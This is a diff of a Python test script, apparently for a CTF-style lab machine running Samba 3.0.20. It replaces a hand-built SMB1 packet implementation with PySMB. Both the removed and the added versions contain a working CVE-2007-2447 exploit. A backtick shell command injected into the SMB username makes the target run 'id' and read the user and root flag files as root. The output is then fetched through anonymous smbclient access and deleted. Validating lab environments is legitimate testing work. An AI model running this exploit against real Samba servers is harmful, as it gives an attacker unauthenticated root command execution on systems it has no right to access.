@@ -6,7 +6,6 @@ import json
 import os
 import re
 import socket
-import struct
 import subprocess
 import sys
 import tempfile
@@ -170,117 +169,63 @@ def check_smb_shares() -> None:
     print("[PASS] SMB 3.0.20 share listing, opt denied, and tmp anonymous RW verified")
 
 
-def _nbss(payload: bytes) -> bytes:
-    return b"\x00" + struct.pack(">I", len(payload))[1:] + payload
-
-
-def _smb_negotiate_ntlm() -> bytes:
-    header = (
-        b"\xffSMB"
-        + b"\x72"              # SMB_COM_NEGOTIATE
-        + b"\x00\x00\x00\x00"  # NT Status
-        + b"\x18"              # Flags
-        + b"\x01\x28"          # Flags2
-        + b"\x00" * 12         # PID high, signature, reserved
-        + b"\x00\x00"          # TID
-        + b"\x01\x00"          # PID
-        + b"\x00\x00"          # UID
-        + b"\x00\x00"          # MID
-    )
-    dialects = b"\x02NT LM 0.12\x00"
-    body = b"\x00" + struct.pack("<H", len(dialects)) + dialects
-    return _nbss(header + body)
-
-
-def _smb_session_setup_usermap(username: str, password: str = "") -> bytes:
-    header = (
-        b"\xffSMB"
-        + b"\x73"              # SMB_COM_SESSION_SETUP_ANDX
-        + b"\x00\x00\x00\x00"
-        + b"\x18"
-        + b"\x01\x20"          # ASCII strings (no Unicode flag needed)
-        + b"\x00" * 12
-        + b"\x00\x00"
-        + b"\x01\x00"
-        + b"\x00\x00"
-        + b"\x00\x00"
-    )
-    pass_b = password.encode("ascii")
-    user_b = username.encode("ascii") + b"\x00"
-    domain_b = b"WORKGROUP\x00"
-    os_b = b"Unix\x00"
-    lanman_b = b"Samba\x00"
-    data = pass_b + user_b + domain_b + os_b + lanman_b
-    # WordCount = 13 words (26 bytes):
-    # B(1)+B(1)+H(2)+H(2)+H(2)+H(2)+I(4)+H(2)+H(2)+I(4)+I(4) = 26
-    params = struct.pack(
-        "<BBHHHHIHHII",
-        0xFF,          # AndXCommand (none)
-        0,             # AndXReserved
-        0,             # AndXOffset
-        4356,          # MaxBufferSize
-        10,            # MaxMpxCount
-        1,             # VcNumber
-        0,             # SessionKey
-        len(pass_b),   # ANSI PasswordLength
-        0,             # Unicode PasswordLength
-        0,             # Reserved
-        0,             # Capabilities
-    )
-    body = b"\x0d" + params + struct.pack("<H", len(data)) + data
-    return _nbss(header + body)
-
-
 def exploit_samba_cve_2007_2447(flags: dict[str, str]) -> None:
-    # Write id, user.txt, and root.txt into /tmp/.lame_e2e_out via real CVE-2007-2447
-    # then read and delete it via anonymous SMB /tmp share (no docker exec, no reverse listener needed!)
-    marker = "lame_e2e_out.txt"
-    cmd = f"id > /tmp/{marker}; cat /home/makis/user.txt >> /tmp/{marker}; cat /root/root.txt >> /tmp/{marker}"
-    username = f"/=`nohup sh -c '{cmd}'`"
+    from smb.SMBConnection import SMBConnection
 
-    with socket.create_connection((TARGET_HOST, SMB139_PORT), timeout=10) as sock:
-        sock.sendall(_smb_negotiate_ntlm())
-        sock.recv(4096)
-        sock.sendall(_smb_session_setup_usermap(username))
-        try:
-            sock.settimeout(3.0)
-            sock.recv(4096)
-        except socket.timeout:
-            pass
+    marker = "lame_samba_e2e_out.txt"
+    payload = (
+        f"id > /tmp/{marker}; "
+        f"cat /home/makis/user.txt >> /tmp/{marker}; "
+        f"cat /root/root.txt >> /tmp/{marker}"
+    )
+    username = f"/=`nohup sh -c '{payload}'`"
 
-    time.sleep(1.5)
+    # Use the SMB1 Session Setup implementation from the public PySMB PoC.
+    conn = SMBConnection(username, "", "", "")
+    try:
+        conn.connect(TARGET_HOST, SMB139_PORT, timeout=1)
+    except Exception:
+        # The vulnerable mapping hook executes before authentication completes.
+        pass
 
     with tempfile.TemporaryDirectory() as tmpdir:
         local_out = Path(tmpdir) / marker
-        try:
-            subprocess.check_call(
+        last_error = ""
+        for _ in range(12):
+            result = subprocess.run(
                 [
                     "smbclient", "-N", "--option=client min protocol=NT1",
                     "-p", str(SMB_PORT), f"//{TARGET_HOST}/tmp",
                     "-c", f"get {marker} {local_out}",
                 ],
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL,
+                capture_output=True,
+                text=True,
                 timeout=15,
             )
-            content = local_out.read_text(encoding="utf-8", errors="ignore")
-        finally:
-            subprocess.run(
-                [
-                    "smbclient", "-N", "--option=client min protocol=NT1",
-                    "-p", str(SMB_PORT), f"//{TARGET_HOST}/tmp",
-                    "-c", f"del {marker}",
-                ],
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL,
-                timeout=15,
-                check=False,
-            )
+            if result.returncode == 0 and local_out.exists():
+                break
+            last_error = f"stdout={result.stdout!r} stderr={result.stderr!r}"
+            time.sleep(0.5)
+        else:
+            raise AssertionError(f"CVE-2007-2447 did not create the result file: {last_error}")
+
+        content = local_out.read_text(encoding="utf-8", errors="ignore")
+        subprocess.run(
+            [
+                "smbclient", "-N", "--option=client min protocol=NT1",
+                "-p", str(SMB_PORT), f"//{TARGET_HOST}/tmp",
+                "-c", f"del {marker}",
+            ],
+            capture_output=True,
+            text=True,
+            timeout=15,
+            check=False,
+        )
 
     assert "uid=0(root)" in content, f"CVE-2007-2447 did not execute as root: {content!r}"
-    assert flags["user"] in content, f"User flag missing from CVE-2007-2447 output: {content!r}"
-    assert flags["root"] in content, f"Root flag missing from CVE-2007-2447 output: {content!r}"
-    print("[PASS] Real Samba 3.0.20 CVE-2007-2447 executed as root; User & Root Flags retrieved")
+    assert flags["user"] in content, f"User Flag missing from Samba RCE output: {content!r}"
+    assert flags["root"] in content, f"Root Flag missing from Samba RCE output: {content!r}"
+    print("[PASS] Samba 3.0.20 CVE-2007-2447 executed as root; User and Root Flags retrieved")
 
 
 def main() -> int:
